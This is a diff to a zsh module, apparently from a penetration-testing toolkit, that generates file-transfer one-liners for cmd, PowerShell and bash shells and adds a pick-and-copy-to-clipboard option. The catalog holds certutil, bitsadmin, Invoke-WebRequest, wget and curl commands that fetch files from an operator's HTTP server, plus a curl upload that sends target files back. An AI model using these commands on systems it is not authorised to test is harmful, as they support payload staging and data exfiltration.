@@ -72,16 +72,48 @@ ii_fhc_pick_port() {
   return 1
 }
 
+# Build the per-shell transfer-method catalog for a direction. Sets
+# II_FHC_CATALOG to LABEL<TAB>COMMAND entries in display order.
+ii_fhc_build_catalog() {
+  local shell_type="$1" dir="$2" d_url="$3" rfile="$4"
+  typeset -g II_FHC_CATALOG=()
+  if [[ "$dir" == up ]]; then
+    case "$shell_type" in
+      cmd)
+        II_FHC_CATALOG+=("certutil"$'\t'"certutil.exe -urlcache -split -f \"${d_url}\" \"${rfile}\"")
+        II_FHC_CATALOG+=("bitsadmin"$'\t'"bitsadmin.exe /transfer ii-download /download /priority normal \"${d_url}\" \"${rfile}\"")
+        II_FHC_CATALOG+=("iwr"$'\t'"powershell.exe -NoProfile -Command \"Invoke-WebRequest -UseBasicParsing -Uri '${d_url}' -OutFile '${rfile}'\"")
+        II_FHC_CATALOG+=("wget"$'\t'"wget.exe \"${d_url}\" -O \"${rfile}\"")
+        II_FHC_CATALOG+=("curl"$'\t'"curl.exe -L \"${d_url}\" -o \"${rfile}\"")
+        ;;
+      powershell)
+        II_FHC_CATALOG+=("iwr"$'\t'"Invoke-WebRequest -UseBasicParsing -Uri '${d_url}' -OutFile \"${rfile}\"")
+        II_FHC_CATALOG+=("curl"$'\t'"curl.exe -L \"${d_url}\" -o \"${rfile}\"")
+        ;;
+      bash)
+        II_FHC_CATALOG+=("wget"$'\t'"wget \"${d_url}\" -O \"${rfile}\"")
+        II_FHC_CATALOG+=("curl"$'\t'"curl -L \"${d_url}\" -o \"${rfile}\"")
+        ;;
+    esac
+  else
+    case "$shell_type" in
+      cmd|powershell) II_FHC_CATALOG+=("curl"$'\t'"curl.exe -F \"files=@${rfile}\" \"${d_url}\"") ;;
+      bash) II_FHC_CATALOG+=("curl"$'\t'"curl -F \"files=@${rfile}\" \"${d_url}\"") ;;
+    esac
+  fi
+}
+
 ii_fhc_upload() {
   # Storage locals use _val suffixes so they do not shadow the globals that
   # ii_fhc_resolve_var looks up dynamically.
-  local shell_type='' lfile_val='' rdir_val='' lport_val=''
+  local shell_type='' lfile_val='' rdir_val='' lport_val='' pic=0 pic_keyword=''
   while (( $# )); do
     case "$1" in
       --shell) [[ $# -gt 1 ]] || { print -u2 -- 'ii: fast-http-cmdgen: --shell needs a value'; return 2; }; shell_type="$2"; shift ;;
       --lfile) [[ $# -gt 1 ]] || { print -u2 -- 'ii: fast-http-cmdgen: --lfile needs a value'; return 2; }; lfile_val="$2"; shift ;;
       --rdir) [[ $# -gt 1 ]] || { print -u2 -- 'ii: fast-http-cmdgen: --rdir needs a value'; return 2; }; rdir_val="$2"; shift ;;
       --lport) [[ $# -gt 1 ]] || { print -u2 -- 'ii: fast-http-cmdgen: --lport needs a value'; return 2; }; lport_val="$2"; shift ;;
+      --pic) pic=1; if (( $# > 1 )) && [[ "$2" != --* ]]; then pic_keyword="$2"; shift; fi ;;
       *) print -u2 -- "ii: fast-http-cmdgen: unknown upload option: $1"; return 2 ;;
     esac
     shift
@@ -89,7 +121,7 @@ ii_fhc_upload() {
   case "$shell_type" in
     cmd|powershell|bash) ;;
     '')
-      print -u2 -- 'ii: fast-http-cmdgen: usage: ii m fast-http-cmdgen upload --shell (cmd|powershell|bash) [--lfile PATH] [--rdir DIR] [--lport N]'
+      print -u2 -- 'ii: fast-http-cmdgen: usage: ii m fast-http-cmdgen upload --shell (cmd|powershell|bash) [--lfile PATH] [--rdir DIR] [--lport N] [--pic [KEYWORD]]'
       return 2 ;;
     *) print -u2 -- "ii: fast-http-cmdgen: unsupported shell type: $shell_type"; return 2 ;;
   esac
@@ -155,7 +187,7 @@ ii_fhc_upload() {
   ii_fhc_pick_port "$lport_val" || return 1
   port="$REPLY"
 
-  local url_name d_url header
+  local url_name d_url header entry picked
   ii_fhc_url_encode "$file_name"
   url_name="$REPLY"
   d_url="http://${lhost_val}:${port}/${url_name}"
@@ -165,28 +197,21 @@ ii_fhc_upload() {
     bash) header='[ Bash ]' ;;
   esac
 
-  if ii_zsh_color_enabled; then
-    print -r -- $'\e[35m'"$header"$'\e[0m'
+  ii_fhc_build_catalog "$shell_type" up "$d_url" "$rfile"
+
+  if (( pic )); then
+    ii_pick_method fast-http-cmdgen "$pic_keyword" "${II_FHC_CATALOG[@]}" || return $?
+    picked="$REPLY"
+    if ii_zsh_clip_copy "$picked"; then print -r -- "copied ${II_PICK_METHOD_LABEL} to clipboard"
+    else print -u2 -- 'ii: fast-http-cmdgen: clipboard copy failed; command follows'; print -r -- "$picked"; fi
   else
-    print -r -- "$header"
+    if ii_zsh_color_enabled; then
+      print -r -- $'\e[35m'"$header"$'\e[0m'
+    else
+      print -r -- "$header"
+    fi
+    for entry in "${II_FHC_CATALOG[@]}"; do print -r -- "${entry#*$'\t'}"; done
   fi
-  case "$shell_type" in
-    cmd)
-      print -r -- "certutil.exe -urlcache -split -f \"${d_url}\" \"${rfile}\""
-      print -r -- "bitsadmin.exe /transfer ii-download /download /priority normal \"${d_url}\" \"${rfile}\""
-      print -r -- "powershell.exe -NoProfile -Command \"Invoke-WebRequest -UseBasicParsing -Uri '${d_url}' -OutFile '${rfile}'\""
-      print -r -- "wget.exe \"${d_url}\" -O \"${rfile}\""
-      print -r -- "curl.exe -L \"${d_url}\" -o \"${rfile}\""
-      ;;
-    powershell)
-      print -r -- "Invoke-WebRequest -UseBasicParsing -Uri '${d_url}' -OutFile \"${rfile}\""
-      print -r -- "curl.exe -L \"${d_url}\" -o \"${rfile}\""
-      ;;
-    bash)
-      print -r -- "wget \"${d_url}\" -O \"${rfile}\""
-      print -r -- "curl -L \"${d_url}\" -o \"${rfile}\""
-      ;;
-  esac
 
   (( $+commands[python3] )) || { print -u2 -- 'ii: fast-http-cmdgen: required command not found: python3'; return 1; }
   print -r -- ''
@@ -195,13 +220,14 @@ ii_fhc_upload() {
 }
 
 ii_fhc_download() {
-  local shell_type='' rfile_val='' ldir_val='' lport_val=''
+  local shell_type='' rfile_val='' ldir_val='' lport_val='' pic=0 pic_keyword=''
   while (( $# )); do
     case "$1" in
       --shell) [[ $# -gt 1 ]] || { print -u2 -- 'ii: fast-http-cmdgen: --shell needs a value'; return 2; }; shell_type="$2"; shift ;;
       --rfile) [[ $# -gt 1 ]] || { print -u2 -- 'ii: fast-http-cmdgen: --rfile needs a value'; return 2; }; rfile_val="$2"; shift ;;
       --ldir) [[ $# -gt 1 ]] || { print -u2 -- 'ii: fast-http-cmdgen: --ldir needs a value'; return 2; }; ldir_val="$2"; shift ;;
       --lport) [[ $# -gt 1 ]] || { print -u2 -- 'ii: fast-http-cmdgen: --lport needs a value'; return 2; }; lport_val="$2"; shift ;;
+      --pic) pic=1; if (( $# > 1 )) && [[ "$2" != --* ]]; then pic_keyword="$2"; shift; fi ;;
       *) print -u2 -- "ii: fast-http-cmdgen: unknown download option: $1"; return 2 ;;
     esac
     shift
@@ -209,7 +235,7 @@ ii_fhc_download() {
   case "$shell_type" in
     cmd|powershell|bash) ;;
     '')
-      print -u2 -- 'ii: fast-http-cmdgen: usage: ii m fast-http-cmdgen download --shell (cmd|powershell|bash) [--rfile PATH] [--ldir DIR] [--lport N]'
+      print -u2 -- 'ii: fast-http-cmdgen: usage: ii m fast-http-cmdgen download --shell (cmd|powershell|bash) [--rfile PATH] [--ldir DIR] [--lport N] [--pic [KEYWORD]]'
       return 2 ;;
     *) print -u2 -- "ii: fast-http-cmdgen: unsupported shell type: $shell_type"; return 2 ;;
   esac
@@ -265,7 +291,7 @@ ii_fhc_download() {
   ii_fhc_pick_port "$lport_val" || return 1
   port="$REPLY"
 
-  local d_url header
+  local d_url header entry picked
   d_url="http://${lhost_val}:${port}/upload"
   case "$shell_type" in
     cmd) header='[ Windows ]' ;;
@@ -273,19 +299,21 @@ ii_fhc_download() {
     bash) header='[ Bash ]' ;;
   esac
 
-  if ii_zsh_color_enabled; then
-    print -r -- $'\e[35m'"$header"$'\e[0m'
+  ii_fhc_build_catalog "$shell_type" down "$d_url" "$rfile_val"
+
+  if (( pic )); then
+    ii_pick_method fast-http-cmdgen "$pic_keyword" "${II_FHC_CATALOG[@]}" || return $?
+    picked="$REPLY"
+    if ii_zsh_clip_copy "$picked"; then print -r -- "copied ${II_PICK_METHOD_LABEL} to clipboard"
+    else print -u2 -- 'ii: fast-http-cmdgen: clipboard copy failed; command follows'; print -r -- "$picked"; fi
   else
-    print -r -- "$header"
+    if ii_zsh_color_enabled; then
+      print -r -- $'\e[35m'"$header"$'\e[0m'
+    else
+      print -r -- "$header"
+    fi
+    for entry in "${II_FHC_CATALOG[@]}"; do print -r -- "${entry#*$'\t'}"; done
   fi
-  case "$shell_type" in
-    cmd|powershell)
-      print -r -- "curl.exe -F \"files=@${rfile_val}\" \"${d_url}\""
-      ;;
-    bash)
-      print -r -- "curl -F \"files=@${rfile_val}\" \"${d_url}\""
-      ;;
-  esac
 
   local us_bin landing
   if (( $+commands[uploadserver] )); then
@@ -307,8 +335,8 @@ ii_fhc_download() {
 ii_module_fast_http_cmdgen_run() {
   local subcommand="${1:-}"
   if [[ -z "$subcommand" ]]; then
-    print -r -- 'usage: ii m fast-http-cmdgen upload   --shell (cmd|powershell|bash) [--lfile PATH] [--rdir DIR] [--lport N]'
-    print -r -- '       ii m fast-http-cmdgen download --shell (cmd|powershell|bash) [--rfile PATH] [--ldir DIR] [--lport N]'
+    print -r -- 'usage: ii m fast-http-cmdgen upload   --shell (cmd|powershell|bash) [--lfile PATH] [--rdir DIR] [--lport N] [--pic [KEYWORD]]'
+    print -r -- '       ii m fast-http-cmdgen download --shell (cmd|powershell|bash) [--rfile PATH] [--ldir DIR] [--lport N] [--pic [KEYWORD]]'
     return 0
   fi
   shift
